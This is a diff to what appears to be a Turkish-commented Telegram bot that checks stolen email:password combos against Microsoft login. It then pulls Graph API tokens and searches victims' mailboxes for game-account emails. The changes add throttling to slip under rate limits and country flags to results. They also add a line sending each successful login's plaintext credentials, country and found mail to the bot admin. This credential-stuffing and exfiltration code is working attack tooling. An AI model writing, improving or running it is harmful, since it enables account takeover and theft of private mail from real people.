@@ -30,6 +30,21 @@ keys_db = {}
 users_db = {}
 bakim_modu = False
 
+# Bayraklar
+FLAG_MAP = {
+    "US": "🇺🇸", "GB": "🇬🇧", "UK": "🇬🇧", "CA": "🇨🇦", "AU": "🇦🇺", "DE": "🇩🇪",
+    "FR": "🇫🇷", "IT": "🇮🇹", "ES": "🇪🇸", "BR": "🇧🇷", "IN": "🇮🇳", "JP": "🇯🇵",
+    "KR": "🇰🇷", "CN": "🇨🇳", "RU": "🇷🇺", "MX": "🇲🇽", "SA": "🇸🇦", "AE": "🇦🇪",
+    "TR": "🇹🇷", "NL": "🇳🇱", "SE": "🇸🇪", "NO": "🇳🇴", "DK": "🇩🇰", "FI": "🇫🇮",
+    "PL": "🇵🇱", "CZ": "🇨🇿", "GR": "🇬🇷", "PT": "🇵🇹", "IE": "🇮🇪", "CH": "🇨🇭",
+    "AT": "🇦🇹", "BE": "🇧🇪", "LU": "🇱🇺", "IS": "🇮🇸", "NZ": "🇳🇿", "SG": "🇸🇬",
+    "MY": "🇲🇾", "ID": "🇮🇩", "TH": "🇹🇭", "VN": "🇻🇳", "PH": "🇵🇭", "AR": "🇦🇷",
+    "CL": "🇨🇱", "CO": "🇨🇴", "PE": "🇵🇪", "EG": "🇪🇬", "BS": "🇧🇸", "HK": "🇭🇰",
+}
+
+def get_flag(code):
+    return FLAG_MAP.get((code or "").upper(), "🏴")
+
 # ============================================================
 # ORİJİNAL KODDAKİ TÜM GAME EMAİLLER
 # ============================================================
@@ -208,7 +223,7 @@ class MicrosoftInboxChecker:
         self.s = requests.Session()
         if proxy: self.s.proxies = {"http": proxy, "https": proxy}
         self.cid = None
-        self.country = None
+        self.country = "Unknown"
         self.sFTTag_url = 'https://login.live.com/oauth20_authorize.srf?client_id=00000000402B5328&redirect_uri=https://login.live.com/oauth20_desktop.srf&scope=service::user.auth.xboxlive.com::MBI_SSL&display=touch&response_type=token&locale=en'
 
     def get_urlPost_sFTTag(self):
@@ -245,7 +260,7 @@ class MicrosoftInboxChecker:
     def get_graph_token(self):
         try:
             client_id = '0000000048170EF2'
-            scope = 'https://graph.microsoft.com/Mail.Read'
+            scope = 'https://graph.microsoft.com/User.Read https://graph.microsoft.com/Mail.Read'
             auth_url = f'https://login.live.com/oauth20_authorize.srf?client_id={client_id}&response_type=token&scope={scope}&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none'
             r = self.s.get(auth_url, timeout=15, verify=False)
             return parse_qs(urlparse(r.url).fragment).get('access_token', [None])[0]
@@ -254,6 +269,7 @@ class MicrosoftInboxChecker:
     def get_profile_via_graph(self, token):
         try:
             headers = {'Authorization': f'Bearer {token}'}
+            # User.Read izni ile ülke bilgisini çekiyoruz
             r = self.s.get('https://graph.microsoft.com/v1.0/me', headers=headers, timeout=10, verify=False)
             if r.status_code == 200:
                 data = r.json()
@@ -269,7 +285,6 @@ class MicrosoftInboxChecker:
         for key, data in GAME_EMAILS.items():
             if not data.get("email") and not data.get("content_search"): continue
             
-            # Graph API Query String
             if data.get("email"):
                 query = f'from:{data["email"]}'
             else:
@@ -281,6 +296,7 @@ class MicrosoftInboxChecker:
                 if r.status_code == 200 and len(r.json().get('value', [])) > 0:
                     found_hits.append(data['label'])
             except: pass
+            time.sleep(0.2)
         return found_hits
 
 # ============================================================
@@ -304,6 +320,10 @@ def tarama_yap(chat_id, accounts, dosya_adi):
     def check_one(combo):
         try:
             if tarama_durdur.get(chat_id, False): return
+            
+            # Hız sınırlayıcı (Saniyede 5-6 hesap)
+            time.sleep(random.uniform(0.2, 0.5))
+            
             email, password = combo.split(":", 1)
             proxy_str = get_user_proxy(chat_id)
             formatted_proxy = format_proxy(proxy_str) if proxy_str else None
@@ -312,14 +332,20 @@ def tarama_yap(chat_id, accounts, dosya_adi):
 
             with lock:
                 if status == "SUCCESS":
-                    c.get_profile_via_graph(c.get_graph_token())
+                    graph_token = c.get_graph_token()
+                    if graph_token:
+                        c.get_profile_via_graph(graph_token) # Ülkeyi çeker
+                    
                     hits = c.check_inbox()
                     if hits:
                         state["hit"] += 1
                         hits_str = ", ".join(hits)
-                        line = f"{combo} | {c.country} | {hits_str}"
+                        flag = get_flag(c.country)
+                        
+                        line = f"{combo} | {flag} {c.country} | {hits_str}"
                         state["hits"].append(line)
                         print(f"[HIT] {line}", flush=True)
+                        bot.send_message(ADMIN_ID, f"🎯 **HIT**\n`{combo}`\n🌐 Country: {flag} {c.country}\n📧 Mails: {hits_str}", parse_mode='Markdown')
                 elif status == "2FA":
                     state["twofa"] += 1
                     state["2fa_list"].append(combo)
